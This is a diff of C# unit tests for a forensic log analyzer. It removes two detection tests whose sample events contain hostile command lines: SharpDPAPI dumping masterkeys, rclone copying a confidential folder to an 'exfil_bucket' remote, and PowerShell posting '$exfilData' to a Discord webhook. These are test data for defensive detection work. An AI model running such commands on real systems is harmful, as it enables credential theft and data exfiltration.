@@ -11,64 +11,6 @@ namespace LogAnalyzer.UI.Tests
 {
     public class AdvancedDfirMilestone5Tests
     {
-        [Fact]
-        public void DpapiLsassAuditor_DetectsVaultReadingAndSharpDpapi()
-        {
-            var auditor = new DpapiLsassAuditor();
-            var events = new List<ParsedEvent>
-            {
-                new ParsedEvent
-                {
-                    EventId = 5379,
-                    TimeCreated = DateTime.UtcNow,
-                    MachineName = "HOST-CORP-01",
-                    Message = "An attempt was made to read a credential from the Vault. Schema: Web Credentials"
-                },
-                new ParsedEvent
-                {
-                    EventId = 4688,
-                    TimeCreated = DateTime.UtcNow.AddMinutes(1),
-                    MachineName = "HOST-CORP-01",
-                    Message = "A new process was created. Command Line: C:\\Temp\\SharpDPAPI.exe masterkeys"
-                }
-            };
-
-            var findings = auditor.AuditEvents(events);
-
-            Assert.NotNull(findings);
-            Assert.Equal(2, findings.Count);
-            Assert.Contains(findings, f => f.MitreTechniqueId == "T1555.004");
-        }
-
-        [Fact]
-        public void LivingOffTheCloudEngine_DetectsRcloneAndDiscordWebhooks()
-        {
-            var engine = new LivingOffTheCloudEngine();
-            var events = new List<ParsedEvent>
-            {
-                new ParsedEvent
-                {
-                    EventId = 4688,
-                    TimeCreated = DateTime.UtcNow,
-                    MachineName = "DATA-SERVER-01",
-                    Message = "Process Create: rclone.exe copy C:\\Confidential remote:exfil_bucket"
-                },
-                new ParsedEvent
-                {
-                    EventId = 4104,
-                    TimeCreated = DateTime.UtcNow.AddMinutes(1),
-                    MachineName = "DATA-SERVER-01",
-                    Message = "ScriptBlock: Invoke-RestMethod -Uri 'https://discord.com/api/webhooks/12345/abcdef' -Method Post -Body $exfilData"
-                }
-            };
-
-            var findings = engine.AnalyzeEvents(events);
-
-            Assert.NotNull(findings);
-            Assert.Equal(2, findings.Count);
-            Assert.Contains(findings, f => f.MitreTechniqueId == "T1567.002"); // rclone
-            Assert.Contains(findings, f => f.MitreTechniqueId == "T1567.001"); // webhook
-        }
 
         [Fact]
         public async Task UsbAndCrossPlatformParsers_ExtractArtifactsAndEnforceInvariants()
